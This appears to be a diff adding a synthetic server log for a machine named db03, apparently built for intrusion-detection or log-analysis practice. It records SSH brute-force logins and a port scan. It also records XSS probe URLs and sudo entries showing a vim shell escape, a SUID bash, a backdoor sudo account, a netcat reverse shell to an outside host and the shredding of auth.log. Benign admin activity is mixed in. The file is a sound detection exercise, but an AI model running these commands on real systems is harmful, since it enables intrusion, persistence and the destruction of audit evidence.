@@ -1,0 +1,72 @@
+Dec 19 00:30:00 db03 sshd[2849]: Failed password for ftpadmin from 203.0.113.85 port 52419 ssh2
+Dec 19 00:30:03 db03 sshd[5358]: Failed password for ftpadmin from 203.0.113.85 port 37273 ssh2
+Dec 19 00:30:06 db03 sshd[3930]: Accepted password for ftpadmin from 203.0.113.85 port 52789 ssh2
+Dec 19 00:33:00 db03 sudo: ftpadmin : TTY=pts/0 ; PWD=/home/ftpadmin ; USER=root ; COMMAND=/usr/bin/vim -c :!/bin/sh
+Dec 19 00:33:25 db03 sudo: ftpadmin : TTY=pts/0 ; PWD=/home/ftpadmin ; USER=root ; COMMAND=/usr/bin/chmod u+s /usr/bin/bash
+Dec 19 01:00:00 db03 kernel: [9000.709067] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=4295 PROTO=TCP SPT=52844 DPT=21 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:02 db03 kernel: [9001.113807] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=59561 PROTO=TCP SPT=48375 DPT=22 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:04 db03 kernel: [9002.371952] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=36097 PROTO=TCP SPT=40678 DPT=23 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:06 db03 kernel: [9003.301058] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=47000 PROTO=TCP SPT=48409 DPT=25 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:08 db03 kernel: [9004.667252] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=54819 PROTO=TCP SPT=51010 DPT=80 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:10 db03 kernel: [9005.599492] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=26027 PROTO=TCP SPT=53940 DPT=110 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:12 db03 kernel: [9006.257932] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=15200 PROTO=TCP SPT=53803 DPT=139 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:14 db03 kernel: [9007.258987] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=56889 PROTO=TCP SPT=50143 DPT=143 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:16 db03 kernel: [9008.508878] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=48579 PROTO=TCP SPT=33496 DPT=443 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:18 db03 kernel: [9009.804025] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=50937 PROTO=TCP SPT=35098 DPT=445 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:20 db03 kernel: [9010.267142] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=49692 PROTO=TCP SPT=52369 DPT=3306 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:22 db03 kernel: [9011.144867] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=19744 PROTO=TCP SPT=58561 DPT=3389 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:24 db03 kernel: [9012.132518] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=53974 PROTO=TCP SPT=41828 DPT=5432 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:26 db03 kernel: [9013.595713] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=38978 PROTO=TCP SPT=56554 DPT=6379 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:28 db03 kernel: [9014.506437] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=46802 PROTO=TCP SPT=58824 DPT=8080 WINDOW=1024 RES=0x00 SYN URGP=0
+Dec 19 01:00:30 db03 kernel: [9015.547673] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.86 DST=198.51.100.10 LEN=44 TTL=52 ID=25885 PROTO=TCP SPT=56859 DPT=9200 WINDOW=1024 RES=0x00 SYN URGP=0
+203.0.113.86 - - [19/Dec/2026:01:05:00 +0300] "GET /s?q=<script>alert(1)</script> HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+203.0.113.86 - - [19/Dec/2026:01:05:04 +0300] "GET /s?q=<img+src=x+onerror=alert(1)> HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+203.0.113.86 - - [19/Dec/2026:01:05:08 +0300] "GET /s?q=javascript:alert(document.cookie) HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+Dec 19 02:00:00 db03 sshd[8099]: Failed password for mert from 203.0.113.87 port 44977 ssh2
+Dec 19 02:00:01 db03 sshd[1698]: Failed password for mert from 203.0.113.87 port 34175 ssh2
+Dec 19 02:00:02 db03 sshd[2013]: Failed password for mert from 203.0.113.87 port 49216 ssh2
+Dec 19 02:00:03 db03 sshd[2677]: Failed password for mert from 203.0.113.87 port 41453 ssh2
+Dec 19 02:00:04 db03 sshd[8809]: Failed password for mert from 203.0.113.87 port 55021 ssh2
+Dec 19 02:00:05 db03 sshd[4473]: Failed password for mert from 203.0.113.87 port 58525 ssh2
+Dec 19 02:00:06 db03 sshd[6033]: Failed password for mert from 203.0.113.87 port 42864 ssh2
+Dec 19 02:00:07 db03 sshd[4350]: Failed password for mert from 203.0.113.87 port 49621 ssh2
+Dec 19 02:00:08 db03 sshd[7727]: Failed password for mert from 203.0.113.87 port 45644 ssh2
+Dec 19 02:00:09 db03 sshd[5602]: Failed password for mert from 203.0.113.87 port 44498 ssh2
+Dec 19 02:00:10 db03 sshd[5275]: Failed password for mert from 203.0.113.87 port 52171 ssh2
+Dec 19 02:00:11 db03 sshd[4238]: Accepted password for mert from 203.0.113.87 port 52144 ssh2
+Dec 19 02:02:00 db03 sudo:     mert : TTY=pts/0 ; PWD=/home/mert ; USER=root ; COMMAND=/usr/sbin/useradd -m -G sudo support
+Dec 19 02:02:25 db03 sudo:     mert : TTY=pts/0 ; PWD=/home/mert ; USER=root ; COMMAND=/usr/bin/id
+Dec 19 02:10:00 db03 sshd[2803]: Accepted password for support from 203.0.113.88 port 44035 ssh2
+Dec 19 02:11:00 db03 sudo:  support : TTY=pts/0 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/python3 -c import pty; pty.spawn('/bin/bash')
+Dec 19 02:11:25 db03 sudo:  support : TTY=pts/0 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/shred /var/log/auth.log
+Dec 19 03:00:00 db03 sshd[6486]: Failed password for ops from 203.0.113.89 port 33939 ssh2
+Dec 19 03:00:01 db03 sshd[7915]: Failed password for ops from 203.0.113.89 port 42164 ssh2
+Dec 19 03:00:02 db03 sshd[5862]: Failed password for ops from 203.0.113.89 port 54996 ssh2
+Dec 19 03:00:03 db03 sshd[6598]: Failed password for ops from 203.0.113.89 port 38344 ssh2
+Dec 19 03:00:04 db03 sshd[6623]: Failed password for ops from 203.0.113.89 port 43695 ssh2
+Dec 19 03:00:05 db03 sshd[8802]: Failed password for ops from 203.0.113.89 port 50752 ssh2
+Dec 19 03:00:06 db03 sshd[8311]: Failed password for ops from 203.0.113.89 port 51741 ssh2
+Dec 19 03:00:07 db03 sshd[5562]: Failed password for ops from 203.0.113.89 port 36410 ssh2
+Dec 19 03:00:08 db03 sshd[6747]: Failed password for ops from 203.0.113.89 port 54479 ssh2
+Dec 19 03:00:09 db03 sshd[2629]: Failed password for ops from 203.0.113.89 port 53741 ssh2
+Dec 19 03:00:10 db03 sshd[7712]: Failed password for ops from 203.0.113.89 port 51793 ssh2
+Dec 19 03:00:11 db03 sshd[3087]: Failed password for ops from 203.0.113.89 port 42337 ssh2
+Dec 19 03:00:12 db03 sshd[1919]: Accepted password for ops from 203.0.113.89 port 35079 ssh2
+Dec 19 03:05:00 db03 sshd[4848]: Accepted publickey for ops from 10.7.0.4 port 53930 ssh2
+Dec 19 03:06:00 db03 sudo:      ops : TTY=pts/0 ; PWD=/home/ops ; USER=root ; COMMAND=/usr/bin/nc 203.0.113.89 4444 -e /bin/bash
+Dec 19 08:00:00 db03 sshd[4783]: Accepted password for ftpadmin from 10.7.0.2 port 53503 ssh2
+Dec 19 08:03:00 db03 sudo: ftpadmin : TTY=pts/0 ; PWD=/home/ftpadmin ; USER=root ; COMMAND=/usr/bin/systemctl restart vsftpd
+Dec 19 09:00:00 db03 sshd[7461]: Failed password for gizem from 10.7.0.3 port 51904 ssh2
+Dec 19 09:00:08 db03 sshd[4542]: Accepted password for gizem from 10.7.0.3 port 37395 ssh2
+Dec 19 09:04:00 db03 sudo:    gizem : TTY=pts/0 ; PWD=/home/gizem ; USER=root ; COMMAND=/usr/sbin/useradd -m tolga
+Dec 19 09:04:25 db03 sudo:    gizem : TTY=pts/0 ; PWD=/home/gizem ; USER=root ; COMMAND=/usr/sbin/visudo
+Dec 19 09:04:50 db03 sudo:    gizem : TTY=pts/0 ; PWD=/home/gizem ; USER=root ; COMMAND=/usr/bin/passwd tolga
+Dec 19 10:00:00 db03 sshd[4860]: Failed password for murat from 10.7.0.9 port 35900 ssh2
+Dec 19 10:00:11 db03 sshd[3718]: Failed password for murat from 10.7.0.9 port 59233 ssh2
+Dec 19 10:00:22 db03 sshd[1445]: Failed password for murat from 10.7.0.9 port 46450 ssh2
+Dec 19 10:00:33 db03 sshd[8249]: Failed password for murat from 10.7.0.9 port 37940 ssh2
+Dec 19 10:00:44 db03 sshd[1064]: Failed password for murat from 10.7.0.9 port 42630 ssh2
+Dec 19 10:00:55 db03 sshd[4399]: Failed password for murat from 10.7.0.9 port 58191 ssh2
+Dec 19 10:01:06 db03 sshd[4301]: Failed password for murat from 10.7.0.9 port 36896 ssh2
+Dec 19 10:01:17 db03 sshd[1262]: Accepted password for murat from 10.7.0.9 port 52824 ssh2
+Dec 19 10:05:00 db03 sudo:    murat : TTY=pts/0 ; PWD=/home/murat ; USER=root ; COMMAND=/usr/bin/apt upgrade
